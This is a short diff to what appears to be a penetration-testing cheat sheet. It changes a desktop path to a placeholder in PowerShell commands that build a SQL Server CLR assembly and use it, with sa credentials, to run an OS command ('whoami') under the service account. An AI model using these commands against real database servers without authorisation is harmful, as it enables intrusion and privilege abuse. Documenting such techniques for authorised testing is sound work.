@@ -124,7 +124,7 @@ The execution takes place with privileges of the **service account**.
 
 ```ps1
 # Create C# code for the DLL, the DLL and SQL query with DLL as hexadecimal string
-Create-SQLFileCLRDll -ProcedureName "runcmd" -OutFile runcmd -OutDir C:\Users\user\Desktop
+Create-SQLFileCLRDll -ProcedureName "runcmd" -OutFile runcmd -OutDir C:\Users\<USER>\Desktop
 
 # Execute command using CLR assembly
 Invoke-SQLOSCmdCLR -Username sa -Password <password> -Instance <instance> -Command "whoami" -Verbose
